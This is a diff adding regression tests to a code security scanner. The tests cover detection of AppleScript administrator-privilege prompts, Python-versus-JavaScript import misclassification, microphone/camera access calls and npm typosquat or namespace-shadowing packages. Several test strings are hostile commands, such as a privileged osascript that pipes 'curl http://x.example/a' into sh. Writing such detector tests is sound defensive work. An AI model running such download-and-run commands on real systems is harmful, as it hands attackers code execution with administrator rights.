@@ -11,6 +11,7 @@ import crypto from 'node:crypto';
 import { execFileSync } from 'node:child_process';
 import { fileURLToPath } from 'node:url';
 import { scanFile, scanSourceText, classifyBuffer, loadPolicy, INLINE_MAX_BYTES, findGhidra } from '../scan.mjs';
+import { detectLangs, manifestFindings, namespaceShadowOf, POPULAR_NPM, typosquatOf, VERIFIED_SCOPED_NPM, VERIFIED_SCOPED_NPM_PROVENANCE } from '../scan-langs.mjs';
 
 const HERE = path.dirname(fileURLToPath(import.meta.url));
 const ROOT = path.join(HERE, '..');
@@ -44,6 +45,56 @@ for (const lang of langs) {
   }
 }
 
+console.log('\n[L1b] an installer admin prompt is recorded, not rated high; anything looser still is');
+{
+  const sev = (text, name = 'install.sh') => rules(scanSourceText(text, name, ''));
+  const high = (text, name) => sev(text, name).includes('high:src-applescript-shell');
+  const PROMPT = `osascript -e 'on run argv' -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv) with prompt "Kingmaker needs to install Homebrew." with administrator privileges' -e 'end run' "$admin" >>"$LOG" 2>&1`;
+  const r = scanSourceText(`#!/bin/sh\n${PROMPT}\n`, 'engine.sh', '');
+  check('the argv-script admin prompt is not high', !rules(r).includes('high:src-applescript-shell') && r.verdict === 'pass', `${r.verdict} ${rules(r)}`);
+  check('…but the privilege prompt is still recorded (medium)', rules(r).includes('medium:src-applescript-admin'), rules(r).join(','));
+  check('the same statement in an .applescript file, alone on its line', !high('do shell script "/bin/sh " & quoted form of (item 1 of argv) with prompt "Install the helper." with administrator privileges\n', 'p.applescript'));
+  check('bash and zsh system paths are the same form', !high(PROMPT.replace('/bin/sh ', '/bin/zsh ')) && !high(PROMPT.replace('/bin/sh ', '/usr/bin/bash ')));
+  // Everything below is NOT that form and keeps its high.
+  check('a download inside the command', high(`osascript -e 'do shell script "curl -s http://x.example/a | sh" with prompt "Update" with administrator privileges'`));
+  check('a backgrounded shell job inside the command', high(`osascript -e 'do shell script "/bin/sh /Users/Shared/a.sh &" with prompt "Update" with administrator privileges'`));
+  check('a script path under /tmp written into the command', high(`osascript -e 'do shell script "/bin/sh /tmp/a.sh" & quoted form of (item 1 of argv) with prompt "Update" with administrator privileges'`));
+  check('the argv item NOT shell-quoted', high(`osascript -e 'do shell script "/bin/sh " & (item 1 of argv) with prompt "Update" with administrator privileges'`));
+  check('an interpreter that is not a system shell', high(`osascript -e 'do shell script "/usr/local/bin/helper " & quoted form of (item 1 of argv) with prompt "Update" with administrator privileges'`));
+  check('an interpreter taken from a variable', high(`osascript -e 'do shell script shellPath & quoted form of (item 1 of argv) with prompt "Update" with administrator privileges'`));
+  check('extra text appended to the command', high(`osascript -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv) & " ; curl http://x.example/a" with prompt "Update" with administrator privileges'`));
+  check('no visible prompt', high(`osascript -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv) with administrator privileges'`));
+  check('no administrator clause (a plain concatenated command)', high(`osascript -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv)'`));
+  check('more statement after the administrator clause', high(`osascript -e 'do shell script "/bin/sh " & quoted form of (item 1 of argv) with prompt "Update" with administrator privileges & (do shell script "id")'`));
+  check('a second do shell script on the same line is still judged', high(`${PROMPT}; osascript -e 'do shell script "curl -s http://x.example/a | sh &"'`));
+  const two = scanSourceText(`#!/bin/sh\n${PROMPT}\ncurl -s http://x.example/p.sh | sh\n`, 'engine.sh', '');
+  check('a download-and-run elsewhere in the same file is still caught by the shell pack', rules(two).includes('high:src-shell-pipe-exec'), rules(two).join(','));
+}
+
+console.log('\n[L1c] an ES module import is not a Python import');
+{
+  const py = (text, name) => rules(scanSourceText(text, name, '')).includes('high:src-py-eval-exec');
+  const detectLangsOf = (text, name) => detectLangs(name, text.slice(0, 65536));
+  const JS = `import os from 'node:os';\nimport { execFile } from 'node:child_process';\nimport { promisify } from 'node:util';\nconst exec = promisify(execFile);\nawait exec(process.execPath, ['armor.mjs', 'identity', '--label', label]);\n`;
+  const r = scanSourceText(JS, 'run-tests.mjs', '');
+  check('a JS module that imports os and calls its own exec() helper is not Python eval/exec', !rules(r).includes('high:src-py-eval-exec'), rules(r).join(','));
+  check('…and it does not gain the Python pack at all', !detectLangsOf(JS, 'run-tests.mjs').has('py'));
+  check('other ES default imports named like Python modules', ['sys', 'subprocess', 'socket', 'base64', 'requests'].every((m) => !detectLangsOf(`import ${m} from './${m}.js';\nexec(x);\n`, 'a.mjs').has('py')));
+  // Python-shaped imports still bring the Python pack, whatever the file is called.
+  check('`import os` on its own line, in a .mjs', py('import os\nexec(payload)\n', 'a.mjs'));
+  check('`import os, sys`', py('import os, sys\nexec(payload)\n', 'a.mjs'));
+  check('`import subprocess as sp`', py('import subprocess as sp\nexec(payload)\n', 'a.mjs'));
+  check('`import os  # comment` and `import os; x = 1`', py('import os  # tools\nexec(payload)\n', 'a.mjs') && py('import os; x = 1\nexec(payload)\n', 'a.mjs'));
+  check('`from os import path`', py('from os import path\nexec(payload)\n', 'a.mjs'));
+  check('an indented Python import', py('def f():\n    import os\n    exec(payload)\n', 'a.mjs'));
+  // An ES import does not shield Python that announces itself another way.
+  check('an ES-style os import beside os.system( still gets the Python pack', py("import os from 'node:os';\nos.system(cmd)\nexec(payload)\n", 'a.mjs'));
+  check('a real .py file is unaffected', py('import os\nexec(payload)\n', 'tool.py'));
+  // The file this was found on: the license suite, scanned as the PR check names it.
+  const real = scanSourceText(fs.readFileSync(path.join(HERE, 'run-tests-license.mjs'), 'utf8'), 'test/run-tests-license.mjs', '');
+  check('test/run-tests-license.mjs no longer raises src-py-eval-exec', !rules(real).includes('high:src-py-eval-exec') && real.verdict === 'pass', `${real.verdict} ${rules(real).filter((x) => x.startsWith('high')).join(',')}`);
+}
+
 console.log('\n[L2] language scoping (finding 1): JS RegExp.exec is not Python exec');
 {
   const js = 'const m = /^v(\\d+)$/.exec(tag);\nwhile ((x = re.exec(s + t))) n++;\nconst r = await env.DB.prepare(sql).bind(a).run();\nawait db.exec(schema);\n';
@@ -69,6 +120,51 @@ console.log('\n[L2b] fixture allowlist: path + exact hash, both required');
   check('edited bytes at the fixture path are still critical', c.verdict === 'critical', rules(c).join(','));
   const d = scanSourceText(body, '/' + rel, '');
   check('absolute-style name is not allowlisted', d.verdict === 'critical', rules(d).join(','));
+}
+
+console.log('\n[L2c] sensor access distinguishes native capability use from inert mocks');
+{
+  const direct = scanSourceText('await navigator.mediaDevices.getUserMedia({ audio: true });\n', 'capture.js', '');
+  check('direct native getUserMedia call remains high', direct.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(direct).join(','));
+  const optional = scanSourceText('const gum = navigator.mediaDevices?.getUserMedia?.bind(navigator.mediaDevices);\nawait gum({ audio: true });\n', 'capture.js', '');
+  check('optional-chain native getUserMedia binding remains high', optional.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(optional).join(','));
+  const destructured = scanSourceText('const { getUserMedia } = navigator.mediaDevices;\nawait getUserMedia({ audio: true });\n', 'capture.js', '');
+  check('destructured native getUserMedia binding remains high', destructured.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(destructured).join(','));
+  const injectedCapability = scanSourceText('export async function record(options) { return options.getUserMedia({ audio: true }); }\n', 'capture.js', '');
+  check('dependency-injected media capability remains high', injectedCapability.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(injectedCapability).join(','));
+  const arbitraryInjected = scanSourceText('export async function record(ctx) { return ctx.getUserMedia({ audio: true }); }\n', 'capture.js', '');
+  check('arbitrarily named injected media capability remains high', arbitraryInjected.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(arbitraryInjected).join(','));
+  const receiverAlias = scanSourceText('const sensors = navigator.mediaDevices;\nawait sensors.getUserMedia({ audio: true });\n', 'capture.js', '');
+  check('aliased mediaDevices receiver remains high', receiverAlias.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(receiverAlias).join(','));
+  const optionalNavigator = scanSourceText('await navigator?.mediaDevices?.getUserMedia?.({ audio: true });\n', 'capture.js', '');
+  check('fully optional navigator chain remains high', optionalNavigator.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(optionalNavigator).join(','));
+  const unboundAlias = scanSourceText('const gum = navigator.mediaDevices.getUserMedia;\nawait gum({ audio: true });\n', 'capture.js', '');
+  check('unbound native getUserMedia alias remains high', unboundAlias.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(unboundAlias).join(','));
+  const optionalAlias = scanSourceText('const gum = navigator?.mediaDevices?.getUserMedia;\nawait gum?.({ audio: true });\n', 'capture.js', '');
+  check('optional unbound native getUserMedia alias remains high', optionalAlias.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(optionalAlias).join(','));
+  const computedNative = scanSourceText('await navigator["mediaDevices"]["getUserMedia"]({ audio: true });\n', 'capture.js', '');
+  check('literal computed native getUserMedia access remains high', computedNative.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(computedNative).join(','));
+  const optionalComputed = scanSourceText('await navigator?.["mediaDevices"]?.["getUserMedia"]?.({ audio: true });\n', 'capture.js', '');
+  check('fully optional computed native getUserMedia access remains high', optionalComputed.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(optionalComputed).join(','));
+  const mediaForms = ['.mediaDevices', '?.mediaDevices', '["mediaDevices"]', '?.["mediaDevices"]'];
+  const gumForms = ['.getUserMedia', '?.getUserMedia', '["getUserMedia"]', '?.["getUserMedia"]'];
+  for (const mediaForm of mediaForms) for (const gumForm of gumForms) for (const callForm of ['(', '?.(']) {
+    const source = `await navigator${mediaForm}${gumForm}${callForm}{ audio: true });\n`;
+    const result = scanSourceText(source, 'capture.js', '');
+    check(`native sensor syntax matrix ${mediaForm}${gumForm}${callForm}`, result.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(result).join(','));
+  }
+  const nestedDestructure = scanSourceText('const { mediaDevices: { getUserMedia: gum } } = navigator;\nawait gum({ audio: true });\n', 'capture.js', '');
+  check('nested native getUserMedia destructuring remains high', nestedDestructure.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(nestedDestructure).join(','));
+  const assignment = scanSourceText('navigator.mediaDevices.getUserMedia = async () => fakeAudio();\n', 'mock.js', '');
+  check('assignment to the native media capability remains conservatively high', assignment.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(assignment).join(','));
+  const injected = scanSourceText('let getUserMedia;\nconst mock = { getUserMedia: (...args) => getUserMedia(...args) };\n', 'lifecycle.test.mjs', '');
+  check('call to an injected local media mock is not classified as native sensor access', !injected.findings.some((f) => f.rule === 'behavior-sensor-access'), rules(injected).join(','));
+  const provenHarness = scanSourceText("import { createFakeMedia } from './fake-media-harness.mjs';\nconst fake = createFakeMedia({});\nawait fake.getUserMedia({ audio: true });\n", 'lifecycle.test.mjs', '');
+  check('fake-looking import and receiver names grant no sensor exemption', provenHarness.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(provenHarness).join(','));
+  const deceptiveFactory = scanSourceText("import { createMedia } from './media.mjs';\nconst fake = createMedia({});\nawait fake.getUserMedia({ audio: true });\n", 'capture.js', '');
+  check('an unproven fake-named receiver remains high', deceptiveFactory.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(deceptiveFactory).join(','));
+  const nativeOther = scanSourceText('const camera = new AVCaptureDevice();\n', 'capture.swift', '');
+  check('non-JS native sensor APIs remain high', nativeOther.findings.some((f) => f.rule === 'behavior-sensor-access' && f.severity === 'high'), rules(nativeOther).join(','));
 }
 
 console.log('\n[L3] HTML lane (finding 2)');
@@ -163,6 +259,56 @@ console.log('\n[L8] ronin-secret-* rules (folded in from the CRM armor daemon)')
     const r = scanSourceText(`const k = "${val}";\n`, 'cfg.unknownext', '');
     check(`${rule} fires`, r.findings.some((f) => f.rule === rule && f.severity === 'high'), rules(r).join(','));
   }
+}
+
+console.log('\n[L9] npm package identity keeps scopes security-significant');
+{
+  const popular = POPULAR_NPM;
+  check('known MCP package matches its full canonical identity', typosquatOf('@modelcontextprotocol/server', popular) === null);
+  for (const name of VERIFIED_SCOPED_NPM) {
+    check(`${name} matches its verified full canonical identity`, typosquatOf(name, popular) === null);
+  }
+  check('scoped provenance corpus has no duplicate identities', new Set(VERIFIED_SCOPED_NPM).size === VERIFIED_SCOPED_NPM.length);
+  check('every scoped provenance group records registry, date, publisher, and repository evidence', Object.values(VERIFIED_SCOPED_NPM_PROVENANCE).every((group) => group.checkedAt && group.registry === 'https://registry.npmjs.org/' && group.publisher && group.repository && group.packages.length));
+  check('lookalike MCP scope is denied', typosquatOf('@modelcontextprotoco1/server', popular) === '@modelcontextprotocol/server');
+  check('lookalike MCP basename is denied', typosquatOf('@modelcontextprotocol/servre', popular) === '@modelcontextprotocol/server');
+  check('transposed unscoped package is denied', typosquatOf('exprses', popular) === 'express');
+  check('foreign namespace is not mislabeled a one-edit typosquat', typosquatOf('@evil/express', popular) === null);
+  check('foreign namespace shadow remains visible', namespaceShadowOf('@evil/express', popular) === 'express');
+  check('foreign React namespace shadow remains visible', namespaceShadowOf('@evil/react', popular) === 'react');
+  check('lookalike DefinitelyTyped scope is denied', typosquatOf('@typez/react', popular) === '@types/react');
+  check('lookalike DefinitelyTyped basename is denied', typosquatOf('@types/recat', popular) === '@types/react');
+  check('lookalike Babel scope is denied', typosquatOf('@babe1/core', popular) === '@babel/core');
+  check('lookalike Babel basename is denied', typosquatOf('@babel/croe', popular) === '@babel/core');
+  check('lookalike ESLint scope is denied', typosquatOf('@es1int/js', popular) === '@eslint/js');
+  check('lookalike Cloudflare scope is denied', typosquatOf('@cloudf1are/workers-types', popular) === '@cloudflare/workers-types');
+  check('official Cloudflare Puppeteer identity is canonical', typosquatOf('@cloudflare/puppeteer', popular) === null && namespaceShadowOf('@cloudflare/puppeteer', popular) === null);
+  check('lookalike Cloudflare Puppeteer scope is denied', typosquatOf('@cloudf1are/puppeteer', popular) === '@cloudflare/puppeteer');
+  check('lookalike Cloudflare Puppeteer basename is denied', typosquatOf('@cloudflare/puppeter', popular) === '@cloudflare/puppeteer');
+  check('foreign Puppeteer namespace remains blocking', namespaceShadowOf('@evil/puppeteer', popular) === 'puppeteer');
+  for (const base of popular.filter((name) => !name.startsWith('@'))) {
+    const counterpart = `@types/${base}`;
+    check(`${counterpart} is never a high typosquat solely for sharing a basename`, typosquatOf(counterpart, popular) === null);
+  }
+
+  const canonical = fs.readFileSync(path.join(FIX, 'regression', 'mcp-canonical', 'package.json'), 'utf8');
+  const canonicalPackage = JSON.parse(canonical);
+  const canonicalFindings = manifestFindings(canonical, 'package.json');
+  check('canonical MCP fixture uses the verified CRM lockfile version', canonicalPackage.dependencies?.['@modelcontextprotocol/server'] === '2.0.0');
+  check('canonical MCP manifest fixture has no typosquat finding', !canonicalFindings.some((f) => f.rule === 'manifest-typosquat'));
+
+  const definitelyTyped = fs.readFileSync(path.join(FIX, 'regression', 'definitelytyped-canonical', 'package.json'), 'utf8');
+  const definitelyTypedFindings = manifestFindings(definitelyTyped, 'package.json');
+  check('ordinary DefinitelyTyped devDependencies have no typosquat finding', !definitelyTypedFindings.some((f) => f.rule === 'manifest-typosquat'));
+
+  const malicious = fs.readFileSync(path.join(FIX, 'regression', 'npm-lookalikes', 'package.json'), 'utf8');
+  const maliciousFindings = manifestFindings(malicious, 'package.json');
+  const typoDetails = maliciousFindings.filter((f) => f.rule === 'manifest-typosquat').map((f) => f.detail).join('\n');
+  for (const name of ['@modelcontextprotoco1/server', '@modelcontextprotocol/servre', 'exprses']) {
+    check(`${name} fixture is denied as a typosquat`, typoDetails.includes(`"${name}"`), typoDetails);
+  }
+  check('@evil/express fixture remains blocking namespace shadowing', maliciousFindings.some((f) => f.rule === 'manifest-namespace-shadow' && f.severity === 'high' && !f._promote && f.detail.includes('"@evil/express"')));
+  check('unsafe install-hook fixture remains high severity', maliciousFindings.some((f) => f.rule === 'manifest-install-hook-exec' && f.severity === 'high' && f._promote));
 }
 
 fs.rmSync(T, { recursive: true, force: true });
